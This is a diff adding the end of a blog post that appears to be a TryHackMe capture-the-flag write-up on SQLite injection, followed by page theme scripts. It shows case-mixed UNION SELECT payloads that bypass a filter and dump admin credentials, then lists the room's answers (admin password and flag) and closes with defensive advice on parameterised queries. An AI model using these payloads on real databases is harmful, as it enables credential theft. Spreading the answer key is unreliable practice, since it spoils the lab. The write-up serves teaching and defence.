+<td><code>smokey&#39; uNiOn sElEcT sql FROM sqlite_master WHERE name=&#39;admintable&#39; AND &#39;1&#39;=&#39;1</code></td>
+</tr>
+<tr>
+<td>Count rows</td>
+<td><code>smokey&#39; uNiOn sElEcT COUNT(*) FROM admintable WHERE &#39;1&#39;=&#39;1</code></td>
+</tr>
+<tr>
+<td>Dump everything</td>
+<td><code>smokey&#39; uNiOn sElEcT group_concat(username||&#39;:&#39;||password) FROM admintable WHERE &#39;1&#39;=&#39;1</code></td>
+</tr>
+</tbody></table>
+<h2>Room answers</h2>
+<table>
+<thead>
+<tr>
+<th>Question</th>
+<th>Answer</th>
+</tr>
+</thead>
+<tbody><tr>
+<td>Admin username</td>
+<td><code>TryHackMeAdmin</code></td>
+</tr>
+<tr>
+<td>Admin password</td>
+<td><code>mamZtAuMlrsEy5bp6q17</code></td>
+</tr>
+<tr>
+<td>Flag</td>
+<td><code>THM{SQLit3_InJ3cTion_is_SimplE_nO?}</code></td>
+</tr>
+</tbody></table>
+<h2>What this says about the defence</h2>
+<p>The room is a clean demonstration of why blacklists fail. It blocked the technique the author expected and nothing else. Comments were banned, but SQL does not need comments to absorb a trailing quote, an always-true comparison does it structurally. Case mixing handled the keyword list, and neither filter ever inspected query grammar.</p>
+<p>The real fixes sit upstream of any filter:</p>
+<ul>
+<li>Use parameterised queries so input is bound as data and never parsed as SQL. No quoting or case trick escapes a bound parameter.</li>
+<li>Return generic errors. The whole chain started because a raw SQLite tokenizer error, including <code>LIMIT 30</code>, was handed to the client.</li>
+<li>Hash stored credentials and keep secrets out of tables reachable by the same query path.</li>
+<li>Treat input filtering as monitoring, not as a security boundary.</li>
+</ul>
+
+    </article>
+  </main>
+
+  <footer>
+    <span class="f-accent">$</span> echo "Made by <span class="f-accent">Aryan Giri</span>" &nbsp;·&nbsp;
+    <a href="https://github.com/giriaryan694-a11y" target="_blank" rel="noopener noreferrer">GitHub</a>
+  </footer>
+
+  <script>
+    /* Theme — synced with main site via same cookie */
+    const themes = ["dark", "light", "eye-saver"];
+
+    const themeData = {
+      "dark": { emoji:"🌙", label:"Dark" },
+      "light": { emoji:"☀️", label:"Light" },
+      "eye-saver": { emoji:"☕", label:"Reading" }
+    };
+
+    function setCookie(n,v,d) {
+      const e = new Date();
+      e.setTime(e.getTime() + d * 86400000);
+      document.cookie = `${n}=${v};expires=${e.toUTCString()};path=/`;
+    }
+
+    function getCookie(n) {
+      const m = document.cookie.match(new RegExp('(^| )' + n + '=([^;]+)'));
+      return m ? m[2] : null;
+    }
+
+    let currentTheme = getCookie("site_theme") || "dark";
+
+    const themeBtn = document.getElementById("theme-btn");
+    const themeEmoji = document.getElementById("theme-emoji");
+
+    function applyTheme(theme, animate = false) {
+      document.body.className = theme === "dark" ? "" : theme;
+      themeEmoji.textContent = themeData[theme].emoji;
+      document.getElementById("theme-label").textContent = themeData[theme].label;
+      setCookie("site_theme", theme, 365);
+
+      if (animate) {
+        themeEmoji.style.animation = "none";
+        themeEmoji.offsetHeight;
+        themeEmoji.style.animation =
+          "popSpin 0.4s cubic-bezier(0.175,0.885,0.32,1.275) forwards";
+      }
+    }
+
+    applyTheme(currentTheme);
+
+    themeBtn.addEventListener("click", () => {
+      currentTheme = themes[(themes.indexOf(currentTheme) + 1) % themes.length];
+      applyTheme(currentTheme, true);
+    });
+
+    /* Links → new tab + copy buttons on code blocks */
+    document.querySelectorAll(".post-content a").forEach(link => {
+      link.setAttribute("target", "_blank");
+      link.setAttribute("rel", "noopener noreferrer");
+    });
+
+    document.querySelectorAll("pre").forEach(pre => {
+      const code = pre.querySelector("code");
+      if (!code) return;
+
+      const btn = document.createElement("button");
+      btn.className = "copy-btn";
+      btn.textContent = "copy";
+
+      btn.onclick = async () => {
+        try {
+          await navigator.clipboard.writeText(code.innerText.trimEnd());
+        } catch {}
+
+        btn.textContent = "✓ copied";
+        btn.classList.add("copied");
+
+        setTimeout(() => {
+          btn.textContent = "copy";
+          btn.classList.remove("copied");
+        }, 2000);
+      };
+
+      pre.appendChild(btn);
+    });
+
+    /* Scroll-aware reveal for article blocks. Keep the title and publication
+       metadata visible; only article content fades in/out as it enters/leaves. */
+    const article = document.querySelector(".post-content");
+
+    const prefersReducedMotion = window.matchMedia &&
+      window.matchMedia("(prefers-reduced-motion: reduce)").matches;
+
+    if (
+      article &&
+      !prefersReducedMotion &&
+      ("IntersectionObserver" in window)
+    ) {
+      const revealTargets = Array.from(article.children).filter(element =>
+        !element.matches("h1, .post-header-meta")
+      );
+
+      const revealObserver = new IntersectionObserver(entries => {
+        entries.forEach(entry => {
+          entry.target.classList.toggle("is-visible", entry.isIntersecting);
+        });
+      }, {
+        root: null,
+        rootMargin: "-56px 0px -10% 0px",
+        threshold: 0
+      });
+
+      revealTargets.forEach((element, index) => {
+        element.classList.add("scroll-reveal");
+        element.style.setProperty(
+          "--reveal-delay",
+          String((index % 3) * 35) + "ms"
+        );
+        revealObserver.observe(element);
+      });
+    }
+  </script>
+</body>
+</html>
